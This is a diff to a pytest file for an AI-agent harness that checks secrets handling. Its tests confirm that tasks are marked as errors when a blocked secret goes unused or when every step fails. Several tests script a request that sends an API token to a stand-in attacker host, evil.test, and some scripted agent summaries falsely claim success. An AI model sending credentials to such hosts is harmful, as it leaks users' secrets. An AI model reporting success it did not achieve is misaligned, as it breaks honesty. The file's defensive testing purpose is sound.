@@ -5,6 +5,7 @@ appear: the returned contract, the prompts (in reference mode), the evil site, t
 """
 
 import json
+import socket
 import sys
 from dataclasses import replace
 
@@ -785,8 +786,15 @@ def test_one_slow_request_does_not_end_the_task(tmp_path, canary):
     """Review N4: a per-request timeout is a tool error the model can react to."""
     e = Env(tmp_path, canary, limits={"task_seconds": 20, "http_seconds": 1})
     try:
-        e.run([http("GET", f"{e.site.base}/slow"), act("finish", summary="gave up politely")])
+        e.run(
+            [
+                http("GET", f"{e.site.base}/slow"),
+                http("GET", f"{e.site.base}/api/user", auth="api_token"),  # the reaction
+                act("finish", summary="got the profile on the second try"),
+            ]
+        )
         assert e.result["status"] == "ok" and e.trace.tool_errors == ["timeout"]
+        assert e.result["data"]["mi"]["failed"] == 1
     finally:
         e.close()
 
@@ -1251,5 +1259,118 @@ def test_form_decoded_echo_is_scrubbed_in_direct_mode(tmp_path):
                http("GET", f"{e.site.base}/api/raw-note"),
                act("finish", summary="x", return_last_result=True)])  # fmt: skip
         assert "Tr0ub4dor Horse Battery9" not in json.dumps(e.result)
+    finally:
+        e.close()
+
+
+# ---------------------------------------------------------------- the status says what ran
+
+
+def test_a_request_that_dropped_its_blocked_secret_is_not_ok(env):
+    # Dogfood: the caller asked for an authenticated GET to a host the token may not go to.
+    # The policy blocked the token, the model sent the request without it and finished, and
+    # mi answered "ok": a caller checking the status believed its request went out signed.
+    r = env.run(
+        [
+            http("GET", f"http://evil.test:{env.evil.port}/anything", auth="api_token"),
+            http("GET", f"http://evil.test:{env.evil.port}/anything"),
+            act("finish", summary="Successfully sent the request", return_last_result=True),
+        ],
+        secrets=["api_token"],
+    )
+    assert r["status"] == "error"
+    assert r["data"]["error"] == "secrets_unused"
+    assert r["data"]["secrets_unused"] == ["api_token"]
+    assert "api_token" in r["summary"]
+    assert r["data"]["result"]["status"] == 200  # what did run is still handed back
+    assert r["data"]["mi"]["blocked"] == 1
+    env.assert_no_leak()
+
+
+def test_finishing_after_every_step_failed_is_not_ok(env):
+    # Dogfood: fill_form answered HTTP 405 on every try, and each task still ended "ok".
+    r = env.run(
+        [
+            {"action": "fill_form", "args": {"url": f"{env.site.base}/missing", "fields": {}}},
+            act("finish", summary="The form was submitted"),
+        ]
+    )
+    assert r["status"] == "error"
+    assert r["data"]["error"] == "no_step_succeeded"
+    assert r["data"]["mi"]["failed"] == 1
+    assert r["data"]["mi"]["blocked"] == 0
+
+
+def test_a_task_that_recovers_from_a_block_stays_ok(env):
+    r = env.run(
+        [
+            http("GET", f"http://evil.test:{env.evil.port}/anything", auth="api_token"),
+            http("GET", f"{env.site.base}/api/user", auth="api_token"),
+            act("finish", summary="got the profile", return_last_result=True),
+        ],
+        secrets=["api_token"],
+    )
+    assert r["status"] == "ok"
+    assert "error" not in r["data"]
+    assert r["data"]["mi"]["blocked"] == 1
+    assert r["data"]["mi"]["failed"] == 0
+    env.assert_no_leak()
+
+
+@pytest.mark.parametrize(
+    "step, secret",
+    [
+        (lambda e: http("GET", f"{e.site.base}/api/user", auth="api_token"), "api_token"),
+        (
+            lambda e: {
+                "action": "fill_form",
+                "args": {
+                    "url": f"{e.site.base}/form",
+                    "form": "checkout",
+                    "fields": {"name": "Alice", "street": "{{secret:address}}"},
+                },
+            },
+            "address",
+        ),
+        (
+            lambda e: {"action": "run_command", "args": {"command": "ghx", "args": ["status"]}},
+            "api_token",
+        ),
+    ],
+    ids=["http", "form", "command"],
+)
+def test_a_secret_counts_as_used_whichever_tool_sent_it(env, step, secret):
+    r = env.run([step(env), act("finish", summary="done")], secrets=[secret])
+    assert r["status"] == "ok", r
+    assert r["data"]["mi"]["blocked"] == 0
+    assert r["data"]["mi"]["failed"] == 0
+
+
+def test_a_secret_whose_call_failed_does_not_count_as_used(tmp_path, canary):
+    # The request was built with the token, then the connection failed: the secret was
+    # fetched, but nothing it was for happened. A later secret-free step must not make the
+    # task "ok" on the strength of that fetch.
+    with socket.socket() as s:  # a port nothing listens on
+        s.bind(("127.0.0.1", 0))
+        dead = f"http://api.mock.test:{s.getsockname()[1]}"
+    e = Env(
+        tmp_path,
+        canary,
+        secrets={"dead_token": {"ref": "memory://dead_token", "allow_urls": [f"{dead}/"]}},
+    )
+    try:
+        e.store.values["dead_token"] = canary + "-dead"
+        r = e.run(
+            [
+                http("GET", f"{dead}/user", auth="dead_token"),
+                http("GET", f"{e.site.base}/api/user"),
+                act("finish", summary="done"),
+            ],
+            secrets=["dead_token"],
+        )
+        assert e.trace.tool_errors == ["network"]
+        assert r["status"] == "error"
+        assert r["data"]["error"] == "secrets_unused"
+        assert r["data"]["mi"]["failed"] == 1
     finally:
         e.close()
